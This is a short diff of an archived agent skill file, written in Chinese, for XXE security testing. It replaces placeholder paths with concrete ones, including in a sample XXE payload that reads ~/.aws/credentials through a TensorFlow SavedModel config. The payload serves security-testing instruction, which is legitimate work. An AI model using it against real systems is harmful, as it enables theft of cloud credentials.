@@ -1,4 +1,4 @@
-<!-- archived from <DSH_HOME>/skills/security/xxe-testing/SKILL.md on 2026-10-21 -->
+<!-- archived from /root/.hermes/skills/security/xxe-testing/SKILL.md on 2026-10-21 -->
 
 ---
 name: xxe-testing
@@ -6,7 +6,7 @@ description: XXE深度测试——从基础文件读取到盲XXE OOB外带，覆
 version: 2.0.0
 ---
 
-> 归档卡：原目录 `<DSH_HOME>/skills/security/xxe-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/xxe-testing/…')`，不要相对 `references/legacy/` 解析。
+> 归档卡：原目录 `/root/.hermes/skills/security/xxe-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/xxe-testing/…')`，不要相对 `references/legacy/` 解析。
 
 
 # XXE 深度测试
@@ -603,7 +603,7 @@ excel-xxe-gen --template template.xlsx \
 <!-- TensorFlow SavedModel配置XXE -->
 <?xml version="1.0"?>
 <!DOCTYPE foo [
-  <!ENTITY xxe SYSTEM "file://<WORKDIR>/.aws/credentials">
+  <!ENTITY xxe SYSTEM "file:///home/user/.aws/credentials">
 ]>
 <saved_model>
   <signature_def>&xxe;</signature_def>
